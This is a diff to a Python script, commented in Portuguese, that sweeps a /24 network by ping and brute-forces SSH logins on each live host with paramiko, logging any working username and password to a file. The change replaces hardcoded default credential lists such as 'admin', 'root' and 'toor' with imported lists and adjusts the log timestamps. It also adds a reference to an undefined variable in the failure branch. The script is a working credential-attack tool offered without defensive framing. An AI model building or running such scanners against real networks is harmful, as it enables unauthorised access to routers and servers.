@@ -1,7 +1,7 @@
 import paramiko
 from datetime import datetime
 from icmplib import ping
-#from router_login import usernames, passwords - não vamo usar isso por enquanto
+from router_login import usernames, passwords
 
 # realiza o brute force SSH em um host específico
 def ssh_brute_force(host, username, passwordList):
@@ -11,8 +11,8 @@ def ssh_brute_force(host, username, passwordList):
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             client.connect(host, username=username, password=password)
             
-            horario = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-            mensagem = f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} às {horario}"
+            horario = datetime.now().strftime("%d/%m/%Y às %H:%M:%S")
+            mensagem = f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} - {horario}"
 
             with open("agent.log", "a", encoding="utf-8") as arquivo:
                 arquivo.write(f"{mensagem}\n")
@@ -25,7 +25,7 @@ def ssh_brute_force(host, username, passwordList):
             client.close()
             return host, password
         except paramiko.AuthenticationException:
-            mensagem = f"Falha na autenticação SSH. Usuário: {username}, Senha: {password}"
+            mensagem = f"Falha na autenticação SSH. Usuário: {username}, Senha: {password} - {horario}"
             with open("agent.log", "a", encoding="utf-8") as arquivo:
                 arquivo.write(f"{mensagem}\n")
             print(mensagem)
@@ -34,8 +34,8 @@ def ssh_brute_force(host, username, passwordList):
 
 def scanNetwork(network):
     faixaIP = [network + "." + str(i) for i in range(1, 255)]
-    username = ["admin", "root", "user"]
-    passwordList = ["admin", "password", "123456", "root", "toor", "guest"]
+    username = usernames
+    passwordList = passwords
 
     for ip in faixaIP:
         if ping(ip, count=1, timeout=1).is_alive:
